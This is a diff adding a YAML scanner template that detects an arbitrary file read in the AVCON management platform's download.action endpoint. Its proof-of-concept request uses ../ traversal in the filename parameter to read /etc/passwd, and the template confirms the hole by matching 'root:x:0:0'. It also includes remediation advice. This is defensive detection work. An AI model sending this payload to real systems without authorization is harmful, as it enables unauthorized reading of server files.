@@ -1,0 +1,59 @@
+Checked: false
+Id: 0
+VulnIde: vuln-conv2-cms-avcon-download-file-read
+CVEId: ''
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: /download.action?filename=../../../../../../../../etc/passwd
+    Headers: ''
+    PostData: ''
+    AdditionalParams: ''
+    Remark: filename 参数未过滤目录穿越，读取 /etc/passwd 验证
+    ExecuteCondition: ''
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains
+    Content: root:x:0:0
+    Logic: ''
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 90
+Author: TestSecScan
+CweId: CWE-22
+CvssScore: '7.5'
+Fingerprint: AVCON
+Lang: [java]
+Tags: [file-read]
+TagStatus: auto
+TagSource: auto
+CvssVector: CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:N/A:N
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: AVCON 系统管理平台 download.action 任意文件读取
+    Description: |
+      AVCON 系统管理平台 /download.action 接口的 filename 参数未做路径校验，
+      可通过 ../ 目录穿越读取服务器任意文件。
+      判定依据（文件内容回显）：读取 /etc/passwd，只有响应包含 root:x:0:0 这一固定内容
+      才判定漏洞存在，普通 404/错误页不会出现该串，误报率低。
+      已知边界：Linux 部署可验证；Windows 部署需换成其它文件路径，本模板不覆盖。
+    Solution: |
+      对 filename 参数做白名单与规范化校验，禁止 .. 穿越；限制下载目录。
+  en:
+    Name: AVCON Management Platform download.action Arbitrary File Read
+    Description: |
+      The filename parameter of /download.action in the AVCON management platform lacks path
+      validation, allowing directory traversal to read arbitrary server files.
+      Detection (file content echo): reads /etc/passwd and requires the fixed string root:x:0:0 in
+      the response, which normal 404/error pages never contain, keeping false positives low.
+      Known limits: verified for Linux deployments only; Windows targets need a different file.
+    Solution: |
+      Validate and normalize the filename parameter with a whitelist; forbid .. traversal.
